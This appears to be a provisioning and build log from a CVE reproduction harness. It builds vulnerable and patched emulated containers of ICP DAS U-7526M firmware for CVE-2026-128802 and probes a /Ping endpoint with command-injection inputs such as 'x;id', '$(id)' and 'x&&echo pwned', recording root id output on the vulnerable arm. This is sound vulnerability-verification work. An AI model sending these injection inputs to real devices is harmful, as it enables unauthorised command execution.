@@ -1,0 +1,271 @@
+## 2027-01-01T19:38:18Z provision
+repo_head=8b9772df8e0d8ae5b258f190b581946eea0b2fff
+branch=cve/CVE-2026-128802
+store_sha256=1c849651247e6744f34eb6ab6591f589e7595e934116c74af526f2fd7d9fa915
+Containerfile_sha256=32a3794edc6c397ed65057c0b462b1e2c725f61674306642962c25e2a1f8f38b
+arms_tsv_sha256=dada6cc75dd456150edb450307907cbb15424f35b23519fed212766e728aac5c
+vuln ff-icpdas-128802-vuln localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln 10.20.0.226:8205 arm_sha256=feedf772d0fc014f5053a096ac7c1b9ed96eb44fcb31d8298f98322d0e492454
+patched ff-icpdas-128802-patched localhost/ff-icpdas-128802-patched:16.0.3.0-patched 10.20.0.226:8206 arm_sha256=e2a48e2d6be887c929e7a87a91bb74fc57dbb62984e72c6e56df26c213b33cf0
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=vuln --build-arg EXPECTED_VERSION=16.0.0.0 --build-arg VICTIM=ff-icpdas-128802-vuln -t localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln /tmp/ff-icpdas-128802-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128802"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128802"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> c5e488661e6
+STEP 6/14: RUN apk add --no-cache python3
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/main/x86_64/APKINDEX.tar.gz
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/community/x86_64/APKINDEX.tar.gz
+(1/17) Installing libbz2 (1.0.8-r6)
+(2/17) Installing libexpat (2.8.1-r0)
+(3/17) Installing libffi (3.4.6-r0)
+(4/17) Installing gdbm (1.23-r1)
+(5/17) Installing xz-libs (5.8.3-r0)
+(6/17) Installing libgcc (13.2.1_git20240309-r1)
+(7/17) Installing libstdc++ (13.2.1_git20240309-r1)
+(8/17) Installing mpdecimal (4.0.0-r0)
+(9/17) Installing ncurses-terminfo-base (6.4_p20240420-r2)
+(10/17) Installing libncursesw (6.4_p20240420-r2)
+(11/17) Installing libpanelw (6.4_p20240420-r2)
+(12/17) Installing readline (8.2.10-r0)
+(13/17) Installing sqlite-libs (3.45.3-r3)
+(14/17) Installing python3 (3.12.13-r0)
+(15/17) Installing python3-pycache-pyc0 (3.12.13-r0)
+(16/17) Installing pyc (3.12.13-r0)
+(17/17) Installing python3-pyc (3.12.13-r0)
+Executing busybox-1.36.1-r31.trigger
+OK: 50 MiB in 31 packages
+--> b902b5b5b4b
+STEP 7/14: COPY app /opt/app
+--> eae7e56d8de
+STEP 8/14: WORKDIR /opt/app
+--> a874f84c4cd
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> b41be7d3980
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.app_sha256())");     file_sha=$(sha256sum /opt/app/pingapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped pingapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/pingapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/pingapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/pingapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import pingapi;                import sys as s; s.stdout.write(pingapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/pingapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh ping x );     [ "$stub" = "WebAllCommand.sh: ping x" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: ping x'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/pingapi.py --arm "${ARM}" --dump-response                  'GET /Ping?host=x%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: ping x' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: ping x;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> 0b3995ba2b1
+STEP 11/14: EXPOSE 8080
+--> 804319545a3
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> 9a17903e937
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> 23129c1c133
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/pingapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln
+--> 43b91655539
+Successfully tagged localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln
+43b91655539cc674de13f8657173c38c6be2713950b0aa83063cc16403d64289
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=patched --build-arg EXPECTED_VERSION=16.0.3.0 --build-arg VICTIM=ff-icpdas-128802-patched -t localhost/ff-icpdas-128802-patched:16.0.3.0-patched /tmp/ff-icpdas-128802-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128802"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128802"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> Using cache c5e488661e674f068ed1c1abcd7a608a4daacbb0315b26891568b506f6d6b0c0
+--> c5e488661e6
+STEP 6/14: RUN apk add --no-cache python3
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/main/x86_64/APKINDEX.tar.gz
+fetch https://dl-cdn.alpinelinux.org/alpine/v3.20/community/x86_64/APKINDEX.tar.gz
+(1/17) Installing libbz2 (1.0.8-r6)
+(2/17) Installing libexpat (2.8.1-r0)
+(3/17) Installing libffi (3.4.6-r0)
+(4/17) Installing gdbm (1.23-r1)
+(5/17) Installing xz-libs (5.8.3-r0)
+(6/17) Installing libgcc (13.2.1_git20240309-r1)
+(7/17) Installing libstdc++ (13.2.1_git20240309-r1)
+(8/17) Installing mpdecimal (4.0.0-r0)
+(9/17) Installing ncurses-terminfo-base (6.4_p20240420-r2)
+(10/17) Installing libncursesw (6.4_p20240420-r2)
+(11/17) Installing libpanelw (6.4_p20240420-r2)
+(12/17) Installing readline (8.2.10-r0)
+(13/17) Installing sqlite-libs (3.45.3-r3)
+(14/17) Installing python3 (3.12.13-r0)
+(15/17) Installing python3-pycache-pyc0 (3.12.13-r0)
+(16/17) Installing pyc (3.12.13-r0)
+(17/17) Installing python3-pyc (3.12.13-r0)
+Executing busybox-1.36.1-r31.trigger
+OK: 50 MiB in 31 packages
+--> 1bd0f0cb670
+STEP 7/14: COPY app /opt/app
+--> 7da1af1ee25
+STEP 8/14: WORKDIR /opt/app
+--> 7635e4b52ce
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> 509798188b3
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.app_sha256())");     file_sha=$(sha256sum /opt/app/pingapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped pingapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/pingapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/pingapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/pingapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import pingapi;                import sys as s; s.stdout.write(pingapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/pingapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh ping x );     [ "$stub" = "WebAllCommand.sh: ping x" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: ping x'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/pingapi.py --arm "${ARM}" --dump-response                  'GET /Ping?host=x%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: ping x' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: ping x;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> b11bf861821
+STEP 11/14: EXPOSE 8080
+--> 07ed75e90c6
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> 71076e6b587
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> 160a316ae88
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/pingapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128802-patched:16.0.3.0-patched
+--> f7b7ffcc4cb
+Successfully tagged localhost/ff-icpdas-128802-patched:16.0.3.0-patched
+f7b7ffcc4cb34a5adb0d00ce9ab351437bf1efb0af58065363bb736db30c0861
+## 2027-01-01T19:38:27Z container state
+vuln  ff-icpdas-128802-vuln  running 43b91655539cc674de13f8657173c38c6be2713950b0aa83063cc16403d64289 a391c1c6be54934efa23e09c93f1ec98fbdfcd224c59ee4a528737acd8d8232d
+patched  ff-icpdas-128802-patched  running f7b7ffcc4cb34a5adb0d00ce9ab351437bf1efb0af58065363bb736db30c0861 2a3241bd34589344365484f882122dedaad33136899d6c49e078acb2ba0aba3c
+## 2027-01-01T19:38:28Z the image's own build transcript
+--- vuln
+SKIP GET /Ping?host=x%3Bid: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x;id: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=%24%28id%29: WebAllCommand.sh ping $(id) (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=$(id): WebAllCommand.sh ping $(id) (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x%60id%60: WebAllCommand.sh ping x`id` (output depends on the base image, checked in the image)
+SKIP GET /ping?host=x;id: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping $(id) (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh ping 10.30.1.1 (exit 0)
+RAN  WebAllCommand.sh ping x&&echo pwned (exit 0)
+RAN  WebAllCommand.sh ping 10.30.1.1 (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: ping x (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)
+--- patched
+SKIP GET /Ping?host=x%3Bid: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x;id: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=%24%28id%29: WebAllCommand.sh ping '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=$(id): WebAllCommand.sh ping '$(id)' (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x%60id%60: WebAllCommand.sh ping 'x`id`' (output depends on the base image, checked in the image)
+SKIP GET /ping?host=x;id: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping 'x;id' (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping '$(id)' (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh ping '10.30.1.1' (exit 0)
+RAN  WebAllCommand.sh ping 'x&&echo pwned' (exit 0)
+RAN  WebAllCommand.sh ping '10.30.1.1' (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
+stub output WebAllCommand.sh: ping x (the installed /usr/local/bin/WebAllCommand.sh matches the model)
+exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)
+## 2027-01-01T19:41:31Z provision
+repo_head=8b9772df8e0d8ae5b258f190b581946eea0b2fff
+branch=cve/CVE-2026-128802
+store_sha256=4b986b45b1e06f56a4c9c2cb564fb8bcdf1e59cdb8acc8d5f6beda7cad0e6965
+Containerfile_sha256=32a3794edc6c397ed65057c0b462b1e2c725f61674306642962c25e2a1f8f38b
+arms_tsv_sha256=dada6cc75dd456150edb450307907cbb15424f35b23519fed212766e728aac5c
+vuln ff-icpdas-128802-vuln localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln 10.20.0.226:8205 arm_sha256=bb391a0331e9940c07ac320bea19b31444794fd7fd543aaf4182c5f4f8e6c18d
+patched ff-icpdas-128802-patched localhost/ff-icpdas-128802-patched:16.0.3.0-patched 10.20.0.226:8206 arm_sha256=a42d4203242962ac20717f168d90f6a90f741706ef7cff8e76186f6938f54253
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=vuln --build-arg EXPECTED_VERSION=16.0.0.0 --build-arg VICTIM=ff-icpdas-128802-vuln -t localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln /tmp/ff-icpdas-128802-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128802"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128802"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> Using cache c5e488661e674f068ed1c1abcd7a608a4daacbb0315b26891568b506f6d6b0c0
+--> c5e488661e6
+STEP 6/14: RUN apk add --no-cache python3
+--> Using cache b902b5b5b4bd985230d6e4bb67bc5ddc50383870b3e4c7a06285cae88965b0c7
+--> b902b5b5b4b
+STEP 7/14: COPY app /opt/app
+--> 457f6f4ef44
+STEP 8/14: WORKDIR /opt/app
+--> 4fc05946821
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> 6dfc6bf0368
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.app_sha256())");     file_sha=$(sha256sum /opt/app/pingapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped pingapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/pingapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/pingapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/pingapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import pingapi;                import sys as s; s.stdout.write(pingapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/pingapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh ping x );     [ "$stub" = "WebAllCommand.sh: ping x" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: ping x'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/pingapi.py --arm "${ARM}" --dump-response                  'GET /Ping?host=x%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: ping x' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: ping x;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> bdbee537386
+STEP 11/14: EXPOSE 8080
+--> 35ea5547cd7
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> e8aa163dcd8
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> 0a8a1cfc28b
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/pingapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln
+--> df08e25f3f1
+Successfully tagged localhost/ff-icpdas-128802-vuln:16.0.0.0-vuln
+df08e25f3f1c044939a778abbcdb8968ff3e6181f0cb5de0aa397cbfcb52d09f
+## operator@10.20.0.226 sudo -n podman build --build-arg BASE_IMAGE=docker.io/library/alpine:3.20 --build-arg ARM=patched --build-arg EXPECTED_VERSION=16.0.3.0 --build-arg VICTIM=ff-icpdas-128802-patched -t localhost/ff-icpdas-128802-patched:16.0.3.0-patched /tmp/ff-icpdas-128802-stage
+## exit 0
+STEP 1/14: FROM docker.io/library/alpine:3.20
+STEP 2/14: ARG ARM
+--> Using cache f829b672544929d704e44d147d8074674d7110ce2111e4bcc54b9eb8a644cf46
+--> f829b672544
+STEP 3/14: ARG EXPECTED_VERSION
+--> Using cache 2467a4e7d67ba0d3512adfaf8111c56a3f5f678f44eb928ed195036b2b09ecef
+--> 2467a4e7d67
+STEP 4/14: ARG VICTIM
+--> Using cache 2390b4e2040aba8a857511c7d507a7515d50168f5a49b657bdcaea1bf0f1952f
+--> 2390b4e2040
+STEP 5/14: LABEL org.opencontainers.image.title="${VICTIM}"       org.opencontainers.image.description="ICP DAS U-7526M ${ARM} arm for CVE-2026-128802"       ff.victim="${VICTIM}"       ff.product="u-7526m_firmware"       ff.cve="CVE-2026-128802"       ff.arm="${ARM}"       ff.version="${EXPECTED_VERSION}"       ff.emulated="true"
+--> Using cache c5e488661e674f068ed1c1abcd7a608a4daacbb0315b26891568b506f6d6b0c0
+--> c5e488661e6
+STEP 6/14: RUN apk add --no-cache python3
+--> Using cache 1bd0f0cb67089ccf8222ba837b5b4a0c9c6ece6376c31f474af6919b45a6954f
+--> 1bd0f0cb670
+STEP 7/14: COPY app /opt/app
+--> 08db9bd2480
+STEP 8/14: WORKDIR /opt/app
+--> 5c9f48d9ace
+STEP 9/14: RUN install -m 755 /opt/app/WebAllCommand.sh /usr/local/bin/WebAllCommand.sh
+--> eab4d0bd2e1
+STEP 10/14: RUN set -eu;     version=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.ARM_FLAGS['${ARM}']['version'])");     [ "$version" = "${EXPECTED_VERSION}" ] || {       echo "app code reports $version, arms.tsv says ${EXPECTED_VERSION}" >&2; exit 1; };     app_sha=$(python3 -c "import sys; sys.path.insert(0, '/opt/app'); import pingapi;               print(pingapi.app_sha256())");     file_sha=$(sha256sum /opt/app/pingapi.py | cut -d' ' -f1);     [ "$app_sha" = "$file_sha" ] || {       echo "arm file cites app_sha256 $app_sha, the shipped pingapi.py is $file_sha" >&2; exit 1; };     [ -x /usr/local/bin/WebAllCommand.sh ] || {       echo "app/WebAllCommand.sh did not land as an executable /usr/local/bin/WebAllCommand.sh" >&2;       exit 1; };     {       echo "arm ${ARM} version ${version} (arms.tsv EXPECTED_VERSION verified)";       echo "app_sha256 ${app_sha} (matches the shipped /opt/app/pingapi.py)";     } > /opt/app/build-version.txt;     python3 /opt/app/pingapi.py --arm "${ARM}" --self-test > /opt/app/build-selftest.txt 2>&1;     python3 /opt/app/pingapi.py --arm "${ARM}" --execute > /opt/app/build-execute.txt 2>&1;     cp /opt/app/build-execute.txt /opt/app/build-probe.txt;     measured=$( /usr/bin/id );     declared=$(python3 -c "import sys; sys.path.insert(0,'/opt/app'); import pingapi;                import sys as s; s.stdout.write(pingapi.DECLARED_STDOUT['id'].strip())");     [ "$measured" = "$declared" ] || {       echo "this image prints '$measured', app/pingapi.py publishes '$declared'" >&2; exit 1; };     stub=$( /usr/local/bin/WebAllCommand.sh ping x );     [ "$stub" = "WebAllCommand.sh: ping x" ] || {       echo "the installed stub printed '$stub', the model says 'WebAllCommand.sh: ping x'" >&2;       exit 1; };     echo "id output $measured (the output the vuln arm's injection returns is this image's own)"       >> /opt/app/build-probe.txt;     echo "stub output $stub (the installed /usr/local/bin/WebAllCommand.sh matches the model)"       >> /opt/app/build-probe.txt;     response=$(python3 /opt/app/pingapi.py --arm "${ARM}" --dump-response                  'GET /Ping?host=x%3Bid');     if [ "${ARM}" = vuln ]; then       echo "$response" | grep -qF "$measured" || {         echo "the vuln arm's answer does not contain this image's measured id output" >&2; exit 1; };       echo "$response" | grep -qF 'WebAllCommand.sh: ping x' || {         echo "the vuln arm's answer does not contain the tool's own output" >&2; exit 1; };       echo "exploit-vuln: EXPLOITED (the answer to the graded request carried this image's id)"         >> /opt/app/build-probe.txt;     else       echo "$response" | grep -qF 'WebAllCommand.sh: ping x;id' || {         echo "the patched arm did not return the injected value as data" >&2; exit 1; };       echo "$response" | grep -qF "$measured" && {         echo "the patched arm still executed the injected id" >&2; exit 1; };       echo "exploit-patched: NOT-VULNERABLE (the value is quoted; no uid= line in the answer)"         >> /opt/app/build-probe.txt;     fi
+--> 792b6f25f28
+STEP 11/14: EXPOSE 8080
+--> a38ba990281
+STEP 12/14: ENV ICPDAS_ARM=${ARM}
+--> ab7fbfc887e
+STEP 13/14: ENV ICPDAS_BIND=0.0.0.0
+--> 3279a66563f
+STEP 14/14: CMD ["sh", "-c", "exec python3 /opt/app/pingapi.py --arm \"$ICPDAS_ARM\"                 --bind \"$ICPDAS_BIND\" --serve 8080"]
+COMMIT localhost/ff-icpdas-128802-patched:16.0.3.0-patched
+--> 1d05c77a0a1
+Successfully tagged localhost/ff-icpdas-128802-patched:16.0.3.0-patched
+1d05c77a0a1e5ecd0b4a14aec5a6c99d0a15893101852d5638a0a52184bd0dff
+## 2027-01-01T19:41:58Z container state
+vuln  ff-icpdas-128802-vuln  running df08e25f3f1c044939a778abbcdb8968ff3e6181f0cb5de0aa397cbfcb52d09f 90181bbf7f1c97e782410d1a59e3887439dbb0b1a62c708e4be8dc618fecc96d
+patched  ff-icpdas-128802-patched  running 1d05c77a0a1e5ecd0b4a14aec5a6c99d0a15893101852d5638a0a52184bd0dff 088b5dff4a9e7ef423262c7389c93bae0b8576be3652d6b9c418448196fe847f
+## 2027-01-01T19:41:58Z the image's own build transcript
+--- vuln
+SKIP GET /Ping?host=x%3Bid: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x;id: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=%24%28id%29: WebAllCommand.sh ping $(id) (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=$(id): WebAllCommand.sh ping $(id) (output depends on the base image, checked in the image)
+SKIP GET /Ping?host=x%60id%60: WebAllCommand.sh ping x`id` (output depends on the base image, checked in the image)
+SKIP GET /ping?host=x;id: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping x;id (output depends on the base image, checked in the image)
+SKIP POST /Ping: WebAllCommand.sh ping $(id) (output depends on the base image, checked in the image)
+RAN  WebAllCommand.sh ping 10.30.1.1 (exit 0)
+RAN  WebAllCommand.sh ping x&&echo pwned (exit 0)
+RAN  WebAllCommand.sh ping 10.30.1.1 (exit 0)
+id output uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video) (the output the vuln arm's injection returns is this image's own)
